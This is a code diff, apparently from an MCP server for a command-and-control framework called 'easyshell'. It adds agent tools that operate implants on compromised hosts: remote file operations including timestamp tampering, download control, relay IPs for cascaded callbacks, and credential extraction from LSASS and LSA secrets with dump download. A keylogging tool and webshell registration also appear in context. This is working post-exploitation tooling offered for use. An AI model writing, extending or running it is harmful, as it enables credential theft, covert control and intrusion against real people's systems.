@@ -3462,6 +3462,138 @@ async def easyshell_screen_keylog(
     return f"keylog {body['action']} ok: {json.dumps(resp.get('data'), ensure_ascii=False)[:1200]}"
 
 
+@mcp.tool()
+async def easyshell_file_op(
+    uid: str,
+    action: str,
+    path: str,
+    target: str = "",
+    refresh_path: str = "",
+) -> str:
+    """文件批量操作（走 v2 /client/file/batch，一条请求一个 op）。
+
+    旧的 /client/file/{copy,mkdir,rename} 已下线（410 file_api_gone），必须走本接口。
+
+    Args:
+        uid: 植入体 UID
+        action: mkdir=建目录 | rename=改名/移动 | copy=复制 | delete=删除 | touch=改时间戳
+        path: 源路径（相对目标系统的完整路径，Windows 用正斜杠）
+        target: action=rename/copy 时的目标路径
+        refresh_path: 操作后顺带刷新的目录（省一次 /file/list）
+    """
+    api = _get_api()
+    uid = await _op_uid(api, uid.strip())
+    act = (action or "").strip().lower()
+    if act not in ("mkdir", "rename", "move", "copy", "delete", "rm", "touch", "stamp"):
+        return f"不支持的 action: {action}（mkdir/rename/copy/delete/touch）"
+    op = {"op": act, "path": path}
+    if act in ("rename", "move", "copy") and target.strip():
+        op["target"] = target.strip()
+    body = {"uid": uid, "ops": [op]}
+    if refresh_path.strip():
+        body["refreshPath"] = refresh_path.strip()
+    resp = await api.post("client/file/batch", json_body=body, timeout=120)
+    if not _ok(resp):
+        return f"文件操作失败({act}): {_err(resp)}"
+    return f"文件操作 {act} 已下发: {path}" + (f" -> {target}" if op.get("target") else "")
+
+
+@mcp.tool()
+async def easyshell_download_control(uid: str, action: str, file_path: str = "") -> str:
+    """控制下载任务：暂停 / 恢复 / 取消 / 删除记录。
+
+    Args:
+        uid: 植入体 UID
+        action: pause | resume | cancel | delete
+        file_path: 目标文件在植入体上的路径（delete 时可留空表示已完成的都清）
+    """
+    api = _get_api()
+    uid = await _op_uid(api, uid.strip())
+    act = (action or "").strip().lower()
+    if act not in ("pause", "resume", "cancel", "delete"):
+        return f"不支持的 action: {action}（pause/resume/cancel/delete）"
+    body = {"uid": uid}
+    if file_path.strip():
+        body["filePath"] = file_path.strip()
+    resp = await api.post(f"client/downloads/{act}", json_body=body)
+    if not _ok(resp):
+        return f"下载控制失败({act}): {_err(resp)}"
+    return f"下载任务已 {act}: {file_path or '(全部匹配项)'}"
+
+
+@mcp.tool()
+async def easyshell_set_relay_ip(uid: str, relay_ip: str) -> str:
+    """手动指定级联中继 IP（多网卡/多网段时用于决定子机回连走哪个地址）。
+
+    Args:
+        uid: 作为父机的主机 UID
+        relay_ip: 子机应连接的中继网段 IP；空字符串表示恢复自动推断
+    """
+    api = _get_api()
+    uid = await _op_uid(api, uid.strip())
+    resp = await api.post("client/topology/relayip",
+                          json_body={"uid": uid, "RelayIP": (relay_ip or "").strip()})
+    if not _ok(resp):
+        return f"设置中继 IP 失败: {_err(resp)}"
+    return f"中继 IP 已设为 {relay_ip or '(自动推断)'}；后续 cascade_bridge 会用它"
+
+
+@mcp.tool()
+async def easyshell_extract_credentials(
+    uid: str,
+    action: str = "capabilities",
+    mode: str = "session",
+    system_path: str = "",
+    security_path: str = "",
+    keep_local: bool = False,
+    hive_dir: str = "",
+) -> str:
+    """凭据主动提取：能力探测 / LSASS 提取 / LSA secrets / 离线解析 / 结果列表与下载。
+
+    Args:
+        uid: 植入体 UID
+        action: capabilities=探测解析器与通道 | lsass=对目标提取 LSASS |
+            lsa_secrets=提取 LSA secrets | offline=解析服务端已有 hive |
+            records=查看提取记录 | dumps=列出 dump 文件 | dump_download=下载 dump
+        mode: action=lsass/lsa_secrets 时 session（对目标下发）| offline（解析已有 hive）
+        system_path / security_path: action=offline 时的 hive 路径（留空自动在 Downloads/<uid> 找）
+        keep_local: 是否保留服务端 hive 副本（默认清理）
+        hive_dir: 会话导出时目标侧落盘目录（默认 %TEMP%<rand>）
+    """
+    api = _get_api()
+    uid = await _op_uid(api, uid.strip())
+    act = (action or "capabilities").strip().lower()
+
+    if act == "capabilities":
+        resp = await api.get("credential/capabilities", params={"uid": uid})
+    elif act == "records":
+        resp = await api.get("credential/extract/records", params={"uid": uid})
+    elif act == "dumps":
+        resp = await api.get("credentials/dumps", params={"uid": uid})
+    elif act == "dump_download":
+        resp = await api.post("credentials/dumps/download",
+                              json_body={"uid": uid, "systemPath": system_path,
+                                         "securityPath": security_path})
+    elif act in ("lsass", "lsa_secrets", "offline"):
+        path = {"lsass": "credential/lsass/extract", "lsa_secrets": "credential/lsa-secrets",
+                "offline": "credential/lsa-secrets"}[act]
+        body = {"uid": uid, "mode": ("offline" if act == "offline" else (mode or "session")),
+                "keepLocal": bool(keep_local)}
+        if system_path.strip():
+            body["systemPath"] = system_path.strip()
+        if security_path.strip():
+            body["securityPath"] = security_path.strip()
+        if hive_dir.strip():
+            body["hiveDir"] = hive_dir.strip()
+        resp = await api.post(path, json_body=body, timeout=300)
+    else:
+        return f"未知 action: {action}"
+
+    if not _ok(resp):
+        return f"凭据提取失败({act}): {_err(resp)}"
+    return f"凭据 {act} ok: {json.dumps(resp.get('data'), ensure_ascii=False)[:1500]}"
+
+
 register_webshell_tools(mcp, api_factory=_get_ws_api)
 
 
